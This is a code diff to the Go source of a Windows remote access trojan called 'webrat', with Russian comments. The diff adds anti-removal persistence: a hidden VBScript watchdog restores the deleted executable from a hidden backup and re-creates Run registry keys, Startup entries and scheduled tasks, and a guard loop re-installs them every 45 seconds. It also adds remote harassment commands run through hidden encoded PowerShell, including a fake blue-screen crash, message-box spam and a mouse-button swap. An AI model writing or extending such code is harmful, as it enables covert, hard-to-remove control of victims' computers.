@@ -26,6 +26,7 @@ import (
 	"sync/atomic"
 	"syscall"
 	"time"
+	"unicode/utf16"
 	"unicode/utf8"
 	"unsafe"
 )
@@ -89,6 +90,13 @@ type fileEnt struct {
 	Dir   bool   `json:"dir"`
 	Size  int64  `json:"size"`
 	Mtime int64  `json:"mtime"`
+}
+
+type msgOpts struct {
+	Text    string `json:"text"`
+	Title   string `json:"title"`
+	Buttons string `json:"buttons"`
+	Icon    string `json:"icon"`
 }
 
 var (
@@ -165,19 +173,22 @@ var (
 	kernel32 = syscall.NewLazyDLL("kernel32.dll")
 	shell32  = syscall.NewLazyDLL("shell32.dll")
 
-	procCreateMutexW       = kernel32.NewProc("CreateMutexW")
-	procSetProcessDPIAware = user32.NewProc("SetProcessDPIAware")
-	procGetDC              = user32.NewProc("GetDC")
-	procReleaseDC          = user32.NewProc("ReleaseDC")
-	procGetSystemMetrics   = user32.NewProc("GetSystemMetrics")
-	procSetCursorPos       = user32.NewProc("SetCursorPos")
-	procMouseEvent         = user32.NewProc("mouse_event")
-	procKeybdEvent         = user32.NewProc("keybd_event")
-	procVkKeyScanW         = user32.NewProc("VkKeyScanW")
-	procMessageBoxW        = user32.NewProc("MessageBoxW")
-	procGetIconInfo        = user32.NewProc("GetIconInfo")
-	procDrawIconEx         = user32.NewProc("DrawIconEx")
-	procDestroyIcon        = user32.NewProc("DestroyIcon")
+	procCreateMutexW          = kernel32.NewProc("CreateMutexW")
+	procSetProcessDPIAware    = user32.NewProc("SetProcessDPIAware")
+	procGetDC                 = user32.NewProc("GetDC")
+	procReleaseDC             = user32.NewProc("ReleaseDC")
+	procGetSystemMetrics      = user32.NewProc("GetSystemMetrics")
+	procSetCursorPos          = user32.NewProc("SetCursorPos")
+	procMouseEvent            = user32.NewProc("mouse_event")
+	procKeybdEvent            = user32.NewProc("keybd_event")
+	procVkKeyScanW            = user32.NewProc("VkKeyScanW")
+	procMessageBoxW           = user32.NewProc("MessageBoxW")
+	procGetIconInfo           = user32.NewProc("GetIconInfo")
+	procDrawIconEx            = user32.NewProc("DrawIconEx")
+	procDestroyIcon           = user32.NewProc("DestroyIcon")
+	procSystemParametersInfoW = user32.NewProc("SystemParametersInfoW")
+	procSendMessageW          = user32.NewProc("SendMessageW")
+	procSwapMouseButton       = user32.NewProc("SwapMouseButton")
 
 	procIsUserAnAdmin = shell32.NewProc("IsUserAnAdmin")
 	procShellExecuteW = shell32.NewProc("ShellExecuteW")
@@ -393,36 +404,6 @@ func addTask(name, target string, everyMinute bool) bool {
 	return c.Run() == nil
 }
 
-// wdScript — сторож: возвращает удалённый файл из скрытой копии wdt.dat и поднимает процесс.
-// Запускается через wscript, поэтому консоль не мигает.
-func wdScript(target string) string {
-	dir := filepath.Dir(target)
-	p := filepath.Join(dir, "wdt.vbs")
-	exe := filepath.Base(target)
-	lines := []string{
-		`' webrat watchdog`,
-		`On Error Resume Next`,
-		`Dim fso, sh, d, exe, bak, alive, p`,
-		`Set fso = CreateObject("Scripting.FileSystemObject")`,
-		`Set sh = CreateObject("WScript.Shell")`,
-		`d = fso.GetParentFolderName(WScript.ScriptFullName)`,
-		`exe = d & "\` + exe + `"`,
-		`bak = d & "\wdt.dat"`,
-		`If Not fso.FileExists(exe) Then`,
-		`  If fso.FileExists(bak) Then fso.CopyFile bak, exe, True`,
-		`End If`,
-		`If Not fso.FileExists(exe) Then WScript.Quit`,
-		`alive = False`,
-		`For Each p In GetObject("winmgmts:\\.\root\cimv2").ExecQuery("Select ProcessId From Win32_Process Where Name='` + exe + `'")`,
-		`  alive = True`,
-		`Next`,
-		`If Not alive Then sh.Run """" & exe & """", 0, False`,
-		``,
-	}
-	os.WriteFile(p, []byte(strings.Join(lines, "\r\n")), 0o644)
-	return p
-}
-
 func startupFile() string {
 	return filepath.Join(os.Getenv("APPDATA"), "Microsoft", "Windows", "Start Menu", "Programs", "Startup", "webrat.cmd")
 }
@@ -434,6 +415,94 @@ func wdStartupPath() string {
 func wdStartup(vbs string) {
 	body := "@echo off\r\nstart \"\" /min \"" + wscriptPath() + "\" //B \"" + vbs + "\"\r\n"
 	os.WriteFile(wdStartupPath(), []byte(body), 0o644)
+}
+
+// wdScript — сторож: возвращает удалённый файл из скрытой копии wdt.dat,
+// поднимает процесс и заново ставит автозапуск, если его снесли.
+func wdScript(target string) string {
+	dir := filepath.Dir(target)
+	p := filepath.Join(dir, "wdt.vbs")
+	exe := filepath.Base(target)
+	lines := []string{
+		`' webrat watchdog`,
+		`On Error Resume Next`,
+		`Dim fso, sh, d, exe, bak, alive, p, q, ws, tr, rl, cmd`,
+		`Set fso = CreateObject("Scripting.FileSystemObject")`,
+		`Set sh = CreateObject("WScript.Shell")`,
+		`d = fso.GetParentFolderName(WScript.ScriptFullName)`,
+		`exe = d & "\` + exe + `"`,
+		`bak = d & "\wdt.dat"`,
+		`q = Chr(34)`,
+		`ws = sh.ExpandEnvironmentStrings("%SystemRoot%\System32\wscript.exe")`,
+		`rl = ""`,
+	}
+	if admin == "1" {
+		lines = append(lines, `rl = " /rl highest"`)
+	}
+	lines = append(lines,
+		`If Not fso.FileExists(exe) Then`,
+		`  If fso.FileExists(bak) Then fso.CopyFile bak, exe, True`,
+		`End If`,
+		`If Not fso.FileExists(exe) Then WScript.Quit`,
+	)
+	if run == "1" {
+		lines = append(lines,
+			`v = sh.RegRead("HKCU\Software\Microsoft\Windows\CurrentVersion\Run\webrat")`,
+			`If Err.Number <> 0 Or v = "" Then`,
+			`  Err.Clear`,
+			`  sh.Run "reg add " & q & "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" & q & " /v webrat /t REG_SZ /d " & q & exe & q & " /f", 0, True`,
+			`End If`,
+			`Err.Clear`,
+		)
+	}
+	if startup == "1" {
+		lines = append(lines,
+			`st = sh.ExpandEnvironmentStrings("%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\webrat.cmd")`,
+			`If Not fso.FileExists(st) Then`,
+			`  Set f = fso.CreateTextFile(st, True)`,
+			`  f.WriteLine "@echo off"`,
+			`  f.WriteLine "start " & q & q & " /min " & q & exe & q`,
+			`  f.Close`,
+			`End If`,
+		)
+	}
+	if schtask == "1" {
+		lines = append(lines,
+			`If sh.Run("schtasks /query /tn " & q & `+qtask()+` & q, 0, True) <> 0 Then`,
+			`  cmd = "schtasks /create /tn " & q & `+qtask()+` & q & " /tr " & q & exe & q & " /sc onlogon /f" & rl`,
+			`  sh.Run cmd, 0, True`,
+			`End If`,
+		)
+	}
+	lines = append(lines,
+		`If sh.Run("schtasks /query /tn " & q & `+qwd()+` & q, 0, True) <> 0 Then`,
+		`  tr = q & ws & q & " //B " & q & WScript.ScriptFullName & q`,
+		`  cmd = "schtasks /create /tn " & q & `+qwd()+` & q & " /tr " & tr & " /sc minute /mo 1 /f" & rl`,
+		`  sh.Run cmd, 0, True`,
+		`End If`,
+		`alive = False`,
+		`For Each p In GetObject("winmgmts:\\.\root\cimv2").ExecQuery("Select ProcessId From Win32_Process Where Name='`+exe+`'")`,
+		`  alive = True`,
+		`Next`,
+		`If Not alive Then sh.Run q & exe & q, 0, False`,
+		``,
+	)
+	os.WriteFile(p, []byte(strings.Join(lines, "\r\n")), 0o644)
+	return p
+}
+
+func qtask() string {
+	if strings.TrimSpace(taskName) == "" {
+		return "webrat"
+	}
+	return strings.TrimSpace(taskName)
+}
+
+func qwd() string {
+	if strings.TrimSpace(wdName) == "" {
+		return "webrat_wd"
+	}
+	return strings.TrimSpace(wdName)
 }
 
 func install() {
@@ -453,17 +522,9 @@ func install() {
 			"/v", "webrat", "/t", "REG_SZ", "/d", target, "/f").Run()
 	}
 	if schtask == "1" {
-		name := strings.TrimSpace(taskName)
-		if name == "" {
-			name = "webrat"
-		}
-		addTask(name, target, false)
+		addTask(qtask(), target, false)
 	}
 	if wd == "1" {
-		name := strings.TrimSpace(wdName)
-		if name == "" {
-			name = "webrat_wd"
-		}
 		bak := filepath.Join(filepath.Dir(target), "wdt.dat")
 		if b, err := os.ReadFile(target); err == nil {
 			if os.WriteFile(bak, b, 0o644) == nil {
@@ -471,9 +532,90 @@ func install() {
 			}
 		}
 		vbs := wdScript(target)
-		if !addTask(name, vbs, true) {
+		if !addTask(qwd(), vbs, true) {
 			wdStartup(vbs)
 		}
+	}
+}
+
+// ---- сторож автозапуска: возвращает снесённые ключ, задачи и файлы ----
+
+func exists(p string) bool {
+	_, err := os.Stat(p)
+	return err == nil
+}
+
+func sizeOf(p string) int64 {
+	st, err := os.Stat(p)
+	if err != nil {
+		return 0
+	}
+	return st.Size()
+}
+
+func taskExists(name string) bool {
+	if strings.TrimSpace(name) == "" {
+		return true
+	}
+	c := exec.Command("schtasks", "/query", "/tn", name)
+	c.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
+	return c.Run() == nil
+}
+
+func runKeyExists() bool {
+	c := exec.Command("reg", "query", `HKCU\Software\Microsoft\Windows\CurrentVersion\Run`, "/v", "webrat")
+	c.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
+	return c.Run() == nil
+}
+
+func guardOnce() {
+	if startup != "1" && run != "1" && schtask != "1" && wd != "1" {
+		return
+	}
+	self, _ := os.Executable()
+	target := targetPath()
+	if sizeOf(target) == 0 {
+		if !copySelf(target) && sizeOf(target) == 0 {
+			target = self
+		}
+	}
+
+	if startup == "1" && !exists(startupFile()) {
+		os.WriteFile(startupFile(), []byte("@echo off\r\nstart \"\" /min \""+target+"\"\r\n"), 0o644)
+	}
+	if run == "1" && !runKeyExists() {
+		exec.Command("reg", "add", `HKCU\Software\Microsoft\Windows\CurrentVersion\Run`,
+			"/v", "webrat", "/t", "REG_SZ", "/d", target, "/f").Run()
+	}
+	if schtask == "1" && !taskExists(taskName) {
+		addTask(qtask(), target, false)
+	}
+	if wd == "1" {
+		dir := filepath.Dir(target)
+		bak := filepath.Join(dir, "wdt.dat")
+		vbs := filepath.Join(dir, "wdt.vbs")
+		if !exists(bak) && exists(target) {
+			if b, err := os.ReadFile(target); err == nil {
+				if os.WriteFile(bak, b, 0o644) == nil {
+					exec.Command("attrib", "+h", bak).Run()
+				}
+			}
+		}
+		if !exists(vbs) {
+			wdScript(target)
+		}
+		if !taskExists(wdName) {
+			if !addTask(qwd(), vbs, true) {
+				wdStartup(vbs)
+			}
+		}
+	}
+}
+
+func guardLoop() {
+	for {
+		time.Sleep(45 * time.Second)
+		guardOnce()
 	}
 }
 
@@ -505,6 +647,241 @@ func uninstall() error {
 	c := exec.Command("cmd", "/c", script)
 	c.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
 	return c.Start()
+}
+
+// ---- fun ----
+
+func psQuote(s string) string {
+	return "'" + strings.ReplaceAll(s, "'", "''") + "'"
+}
+
+func psEncoded(script string) *exec.Cmd {
+	u := utf16.Encode([]rune(script))
+	b := make([]byte, len(u)*2)
+	for i, r := range u {
+		b[i*2] = byte(r)
+		b[i*2+1] = byte(r >> 8)
+	}
+	enc := base64.StdEncoding.EncodeToString(b)
+	c := exec.Command("powershell", "-NoProfile", "-NonInteractive", "-ExecutionPolicy", "Bypass", "-EncodedCommand", enc)
+	c.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
+	return c
+}
+
+func openURL(u string) error {
+	u = strings.TrimSpace(u)
+	if u == "" {
+		return fmt.Errorf("пустая ссылка")
+	}
+	if !strings.Contains(u, "://") {
+		u = "https://" + u
+	}
+	verb, _ := syscall.UTF16PtrFromString("open")
+	file, _ := syscall.UTF16PtrFromString(u)
+	r, _, _ := procShellExecuteW.Call(0, uintptr(unsafe.Pointer(verb)), uintptr(unsafe.Pointer(file)), 0, 0, 1)
+	if r <= 32 {
+		return fmt.Errorf("не удалось открыть ссылку")
+	}
+	return nil
+}
+
+func setWall(data string) (string, error) {
+	b, err := base64.StdEncoding.DecodeString(data)
+	if err != nil || len(b) < 8 {
+		return "", fmt.Errorf("картинка не получена")
+	}
+	if len(b) > 12*1024*1024 {
+		return "", fmt.Errorf("картинка больше 12 мб")
+	}
+	dir := filepath.Join(os.Getenv("APPDATA"), "webrat")
+	os.MkdirAll(dir, 0o755)
+	ext := ".jpg"
+	if bytes.HasPrefix(b, []byte("\x89PNG")) {
+		ext = ".png"
+	}
+	p := filepath.Join(dir, "wall"+ext)
+	if err := os.WriteFile(p, b, 0o644); err != nil {
+		return "", err
+	}
+	exec.Command("reg", "add", `HKCU\Control Panel\Desktop`, "/v", "WallpaperStyle", "/t", "REG_SZ", "/d", "10", "/f").Run()
+	exec.Command("reg", "add", `HKCU\Control Panel\Desktop`, "/v", "TileWallpaper", "/t", "REG_SZ", "/d", "0", "/f").Run()
+	ptr, _ := syscall.UTF16PtrFromString(p)
+	ok, _, _ := procSystemParametersInfoW.Call(0x0014, 0, uintptr(unsafe.Pointer(ptr)), 0x01|0x02)
+	if ok == 0 {
+		return "", fmt.Errorf("система не приняла обои")
+	}
+	return "обои заменены", nil
+}
+
+var msgBtn = map[string]uintptr{
+	"ok": 0x0, "okcancel": 0x1, "yesno": 0x4, "yesnocancel": 0x3, "retrycancel": 0x5,
+}
+
+var msgIco = map[string]uintptr{
+	"error": 0x10, "question": 0x20, "warn": 0x30, "info": 0x40,
+}
+
+var msgRes = map[uintptr]string{
+	1: "ok", 2: "cancel", 6: "да", 7: "нет", 10: "повтор", 11: "продолжить",
+}
+
+func showMsg(o msgOpts) (string, error) {
+	text := strings.TrimSpace(o.Text)
+	if text == "" {
+		return "", fmt.Errorf("пустой текст")
+	}
+	if len(text) > 2000 {
+		text = text[:2000]
+	}
+	title := strings.TrimSpace(o.Title)
+	if title == "" {
+		title = "webrat"
+	}
+	flags := msgBtn[o.Buttons] | msgIco[o.Icon] | 0x4000 | 0x40000
+	t, _ := syscall.UTF16PtrFromString(text)
+	cp, _ := syscall.UTF16PtrFromString(title)
+	r, _, _ := procMessageBoxW.Call(0, uintptr(unsafe.Pointer(t)), uintptr(unsafe.Pointer(cp)), flags)
+	if s, ok := msgRes[r]; ok {
+		return s, nil
+	}
+	return fmt.Sprintf("код %d", r), nil
+}
+
+func spamMsg(o msgOpts, count, delay int) string {
+	if count < 1 {
+		count = 1
+	}
+	if count > 200 {
+		count = 200
+	}
+	if delay < 0 {
+		delay = 0
+	}
+	go func() {
+		for i := 0; i < count; i++ {
+			showMsg(o)
+			if delay > 0 {
+				time.Sleep(time.Duration(delay) * time.Millisecond)
+			}
+		}
+	}()
+	return fmt.Sprintf("запущено %d окон", count)
+}
+
+func speak(text string) (string, error) {
+	text = strings.TrimSpace(text)
+	if text == "" {
+		return "", fmt.Errorf("пустой текст")
+	}
+	if len(text) > 1500 {
+		text = text[:1500]
+	}
+	script := "Add-Type -AssemblyName System.Speech\r\n" +
+		"$s = New-Object System.Speech.Synthesis.SpeechSynthesizer\r\n" +
+		"$s.Speak(" + psQuote(text) + ")"
+	go psEncoded(script).Run()
+	return "говорю", nil
+}
+
+func bsodScript() string {
+	return strings.Join([]string{
+		"Add-Type -AssemblyName System.Windows.Forms",
+		"Add-Type -AssemblyName System.Drawing",
+		"$f = New-Object Windows.Forms.Form",
+		"$f.FormBorderStyle = 'None'",
+		"$f.WindowState = 'Maximized'",
+		"$f.TopMost = $true",
+		"$f.KeyPreview = $true",
+		"$f.BackColor = [Drawing.Color]::FromArgb(0,120,215)",
+		"$big = New-Object Windows.Forms.Label",
+		"$big.Text = ':('",
+		"$big.Font = New-Object Drawing.Font('Segoe UI', 90)",
+		"$big.ForeColor = [Drawing.Color]::White",
+		"$big.AutoSize = $true",
+		"$big.Location = New-Object Drawing.Point(90, 110)",
+		"$f.Controls.Add($big)",
+		"$t = New-Object Windows.Forms.Label",
+		"$t.Text = \"На вашем ПК возникла проблема, и его необходимо перезагрузить.`nКод ошибки: CRITICAL_PROCESS_DIED`n`n0% завершено\"",
+		"$t.Font = New-Object Drawing.Font('Segoe UI', 20)",
+		"$t.ForeColor = [Drawing.Color]::White",
+		"$t.AutoSize = $true",
+		"$t.Location = New-Object Drawing.Point(100, 320)",
+		"$f.Controls.Add($t)",
+		"$f.Add_KeyDown({ $f.Close() })",
+		"$f.Add_Click({ $f.Close() })",
+		"$f.ShowDialog()",
+	}, "\r\n")
+}
+
+func volume(dir string, count int) string {
+	if count < 1 {
+		count = 5
+	}
+	if count > 60 {
+		count = 60
+	}
+	if dir == "mute" {
+		procKeybdEvent.Call(0xAD, 0, 0, 0)
+		procKeybdEvent.Call(0xAD, 0, 2, 0)
+		return "звук переключён"
+	}
+	code := uintptr(0xAF)
+	label := "громче"
+	if dir == "down" {
+		code = 0xAE
+		label = "тише"
+	}
+	for i := 0; i < count; i++ {
+		procKeybdEvent.Call(code, 0, 0, 0)
+		procKeybdEvent.Call(code, 0, 2, 0)
+		time.Sleep(30 * time.Millisecond)
+	}
+	return fmt.Sprintf("%s на %d", label, count)
+}
+
+func setClip(text string) (string, error) {
+	if strings.TrimSpace(text) == "" {
+		return "", fmt.Errorf("пустой текст")
+	}
+	if len(text) > 20000 {
+		text = text[:20000]
+	}
+	out, err := psEncoded("Set-Clipboard -Value " + psQuote(text)).CombinedOutput()
+	if err != nil {
+		return "", fmt.Errorf("%s", strings.TrimSpace(decodeOut(out)))
+	}
+	return "скопировано", nil
+}
+
+func swapButtons() string {
+	cur, _, _ := procGetSystemMetrics.Call(23)
+	if cur != 0 {
+		procSwapMouseButton.Call(0)
+		return "кнопки как обычно"
+	}
+	procSwapMouseButton.Call(1)
+	return "кнопки мыши поменяны"
+}
+
+func toggleIcons() (string, error) {
+	out, _ := exec.Command("reg", "query",
+		`HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\Advanced`, "/v", "HideIcons").Output()
+	hidden := strings.Contains(strings.ToLower(string(out)), "0x1")
+	val := "1"
+	if hidden {
+		val = "0"
+	}
+	c := exec.Command("reg", "add", `HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\Advanced`,
+		"/v", "HideIcons", "/t", "REG_DWORD", "/d", val, "/f")
+	c.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
+	if err := c.Run(); err != nil {
+		return "", err
+	}
+	exec.Command("ie4uinit.exe", "-show").Run()
+	if hidden {
+		return "иконки показаны", nil
+	}
+	return "иконки скрыты", nil
 }
 
 // ---- discord webhook ----
@@ -1683,6 +2060,46 @@ func handle(c cmd) {
 		if err == nil {
 			data = base64.StdEncoding.EncodeToString(b)
 		}
+	case "wall":
+		data, err = setWall(c.Data)
+	case "url":
+		err = openURL(c.Arg)
+		if err == nil {
+			data = "открыто"
+		}
+	case "msg":
+		var o msgOpts
+		if json.Unmarshal([]byte(c.Arg), &o) != nil {
+			err = fmt.Errorf("битые параметры")
+			break
+		}
+		data, err = showMsg(o)
+	case "spam":
+		var o msgOpts
+		if json.Unmarshal([]byte(c.Arg), &o) != nil {
+			err = fmt.Errorf("битые параметры")
+			break
+		}
+		count, _ := strconv.Atoi(strings.TrimSpace(c.Data))
+		delay, _ := strconv.Atoi(strings.TrimSpace(c.Arg))
+		data = spamMsg(o, count, delay)
+	case "speak":
+		data, err = speak(c.Arg)
+	case "bsod":
+		go psEncoded(bsodScript()).Run()
+		data = "синий экран показан"
+	case "monitor":
+		procSendMessageW.Call(0xffff, 0x0112, 0xF170, 2)
+		data = "монитор выключен"
+	case "volume":
+		count, _ := strconv.Atoi(strings.TrimSpace(c.Data))
+		data = volume(strings.TrimSpace(strings.ToLower(c.Arg)), count)
+	case "clip":
+		data, err = setClip(c.Arg)
+	case "swap":
+		data = swapButtons()
+	case "icons":
+		data, err = toggleIcons()
 	case "uninstall":
 		err = uninstall()
 		if err == nil {
@@ -1752,6 +2169,7 @@ func main() {
 	}
 	procSetProcessDPIAware.Call()
 	install()
+	go guardLoop()
 	setID(machineID())
 	go captureLoop()
 	go thumbLoop()
